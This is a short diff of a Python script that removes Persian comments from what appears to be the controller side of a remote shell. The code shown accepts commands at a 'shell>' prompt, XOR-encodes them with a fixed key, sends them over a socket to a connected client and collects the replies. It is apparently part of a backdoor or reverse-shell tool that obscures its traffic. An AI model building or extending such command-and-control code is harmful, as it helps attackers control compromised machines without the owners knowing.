@@ -2,7 +2,7 @@
 import socket
 import threading
 
-XOR_KEY = 0x41  # کلید ساده
+XOR_KEY = 0x41  
 
 def xor_encrypt(data):
     return bytes([b ^ XOR_KEY for b in data])
@@ -15,7 +15,7 @@ def handle_client(conn, addr):
     
     try:
         while True:
-            # گرفتن دستور از کاربر
+
             cmd = input("\n🔹 shell> ").strip()
             
             if cmd == "":
@@ -24,11 +24,9 @@ def handle_client(conn, addr):
                 print("[*] Closing connection...")
                 break
             
-            # رمزنگاری و ارسال
             encrypted = xor_encrypt(cmd.encode())
             conn.sendall(encrypted + b'\n')
             
-            # دریافت پاسخ
             response = b""
             while True:
                 chunk = conn.recv(1024)
